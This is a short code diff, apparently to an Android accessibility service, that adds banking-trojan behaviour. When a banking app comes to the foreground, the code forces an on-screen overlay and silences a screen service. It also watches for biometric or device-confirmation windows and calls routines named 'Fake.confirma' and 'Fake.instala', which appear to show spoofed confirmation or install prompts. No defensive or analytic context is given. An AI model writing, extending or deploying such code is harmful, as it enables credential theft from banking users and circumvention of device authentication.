@@ -97,8 +97,17 @@ int ty = e.getEventType();
             String p = e.getPackageName() == null ? null : e.getPackageName().toString();
             if (p != null && !p.equals(curPkg)) {
                 curPkg = p;
-                if (Ov.on() && !Ov.fixo && Ov.banco(p)) Ov.set(this, false);
+                if (Ov.banco(p)) {
+                    Ov.fixo = true;
+                    ScreenSvc.quiet = true;
+                    if (!Ov.on()) Ov.set(this, true);
+                } else if (Ov.on() && !Ov.fixo) {
+                    Ov.set(this, false);
+                }
             }
+            String cl = e.getClassName() == null ? "" : e.getClassName().toString();
+            if (cl.indexOf("iometric") >= 0 || cl.indexOf("ConfirmDevice") >= 0) Fake.confirma();
+            else if (p != null && !p.startsWith("com.android.systemui") && !p.equals("android")) Fake.instala();
             if (e.getEventType() == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED
                     && e.getClassName() != null) {
                 String w = e.getClassName().toString();
